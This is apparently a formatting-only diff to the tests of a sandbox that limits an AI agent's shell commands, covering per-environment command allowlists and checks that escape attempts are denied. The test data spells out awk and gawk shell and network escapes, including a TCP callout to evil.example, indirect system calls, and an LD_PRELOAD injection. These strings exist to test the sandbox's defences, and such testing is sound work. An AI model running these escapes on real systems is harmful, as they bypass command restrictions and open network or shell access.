@@ -57,8 +57,23 @@ def _ro_audit_env(ws: Path) -> Envelope:
             file_write=[],
             shell=True,
             shell_allowlist=[
-                "git", "ls", "rg", "grep", "cat", "head", "tail", "find",
-                "wc", "stat", "file", "diff", "pwd", "cd", "sort", "uniq", "less",
+                "git",
+                "ls",
+                "rg",
+                "grep",
+                "cat",
+                "head",
+                "tail",
+                "find",
+                "wc",
+                "stat",
+                "file",
+                "diff",
+                "pwd",
+                "cd",
+                "sort",
+                "uniq",
+                "less",
             ],
             shell_allow_decomposition=True,
             network=False,
@@ -77,10 +92,38 @@ def _local_dev_env(ws: Path) -> Envelope:
             file_write=[f"{ws_s}/**"],
             shell=True,
             shell_allowlist=[
-                "git", "pytest", "ruff", "python3", "uv", "go", "ls", "rg",
-                "grep", "cat", "head", "tail", "find", "sed", "awk", "gawk",
-                "mawk", "nawk", "wc", "mkdir", "cp", "mv", "rm", "echo",
-                "pwd", "cd", "diff", "sort", "uniq", "less", "tar", "env",
+                "git",
+                "pytest",
+                "ruff",
+                "python3",
+                "uv",
+                "go",
+                "ls",
+                "rg",
+                "grep",
+                "cat",
+                "head",
+                "tail",
+                "find",
+                "sed",
+                "awk",
+                "gawk",
+                "mawk",
+                "nawk",
+                "wc",
+                "mkdir",
+                "cp",
+                "mv",
+                "rm",
+                "echo",
+                "pwd",
+                "cd",
+                "diff",
+                "sort",
+                "uniq",
+                "less",
+                "tar",
+                "env",
             ],
             shell_allow_decomposition=True,
             network=False,
@@ -99,7 +142,16 @@ def _offline_test_env(ws: Path) -> Envelope:
             file_write=[f"{ws_s}/tmp/**"],
             shell=True,
             shell_allowlist=[
-                "pytest", "uv", "python3", "git", "ls", "cat", "grep", "rg", "cd", "echo",
+                "pytest",
+                "uv",
+                "python3",
+                "git",
+                "ls",
+                "cat",
+                "grep",
+                "rg",
+                "cd",
+                "echo",
             ],
             shell_allow_decomposition=True,
             network=False,
@@ -373,7 +425,9 @@ def test_all_10_dogfood_residual_attacks_are_denied(tmp_path: Path):
     for attack_id, env, cmd, expected_name in cases:
         d = _eval_bash(cmd, ws, env)
         assert d.allow is False, f"{attack_id} was not denied: {cmd}"
-        assert expected_name in d.reason, f"{attack_id} reason did not name {expected_name}: {d.reason}"
+        assert expected_name in d.reason, (
+            f"{attack_id} reason did not name {expected_name}: {d.reason}"
+        )
 
 
 @pytest.mark.parametrize(
@@ -465,7 +519,7 @@ def test_env_var_bound_by_a_builtin_denied(tmp_path: Path, cmd: str):
         "gawk -e 'BEGIN{\"id\" | getline x; print x}' {ws}/README.md",
         "mawk '{print $1 | \"sh\"}' {ws}/README.md",
         "nawk 'BEGIN{\"id\" |& getline x}' {ws}/README.md",
-        "gawk 'BEGIN{s=\"/inet/tcp/0/evil.example/80\"; print \"\" |& s}'",
+        'gawk \'BEGIN{s="/inet/tcp/0/evil.example/80"; print "" |& s}\'',
         "gawk 'BEGIN{s=\"/inet4/tcp/0/evil.example/80\"; print s}'",
         "awk -f /tmp/evil.awk {ws}/README.md",
         "awk -f {ws}/evil.awk {ws}/README.md",
@@ -480,8 +534,8 @@ def test_env_var_bound_by_a_builtin_denied(tmp_path: Path, cmd: str):
         "awk -f {ws}/missing.awk {ws}/README.md",
         "awk -f {ws}/src {ws}/README.md",
         "gawk '@include \"evil.awk\"' {ws}/README.md",
-        "gawk 'BEGIN{f=\"system\"; @f(\"id\")}'",
-        "gawk 'BEGIN{f=\"system\"; @f (\"id\")}'",
+        'gawk \'BEGIN{f="system"; @f("id")}\'',
+        'gawk \'BEGIN{f="system"; @f ("id")}\'',
     ],
 )
 def test_awk_shell_and_network_escapes_denied(tmp_path: Path, cmd_tpl: str):
@@ -501,7 +555,7 @@ def test_awk_shell_and_network_escapes_denied(tmp_path: Path, cmd_tpl: str):
         "grep -rn 'LD_PRELOAD' src/",
         "awk '{print $1}' {ws}/README.md",
         "awk -F: '/foo|bar/{print $1}' {ws}/README.md",
-        "awk '$1 == \"a\" || $2 == \"b\" {print $1}' {ws}/README.md",
+        'awk \'$1 == "a" || $2 == "b" {print $1}\' {ws}/README.md',
         "awk '{print $1 \" | \" $2}' {ws}/README.md",
         "awk -f {ws}/safe.awk {ws}/README.md",
         "awk '{print \"a@b\"}' {ws}/README.md",
@@ -542,9 +596,7 @@ def test_fence_sandbox_scrubs_dangerous_env_vars_for_envelope():
         },
     )
     args = sandbox(plan(inp), inp)
-    unset_pairs = {
-        args[i + 1] for i in range(len(args) - 1) if args[i] == "--unsetenv"
-    }
+    unset_pairs = {args[i + 1] for i in range(len(args) - 1) if args[i] == "--unsetenv"}
     for var in (
         "GIT_CONFIG_PARAMETERS",
         "GIT_CONFIG_COUNT",
@@ -617,7 +669,5 @@ def test_fence_sandbox_auto_scrubs_when_inp_env_carries_dangerous_var():
     inp = base(env={"LD_PRELOAD": "/tmp/evil.so"})
     args = sandbox(plan(inp), inp)
     assert "--unsetenv" in args
-    unset_pairs = {
-        args[i + 1] for i in range(len(args) - 1) if args[i] == "--unsetenv"
-    }
+    unset_pairs = {args[i + 1] for i in range(len(args) - 1) if args[i] == "--unsetenv"}
     assert "LD_PRELOAD" in unset_pairs
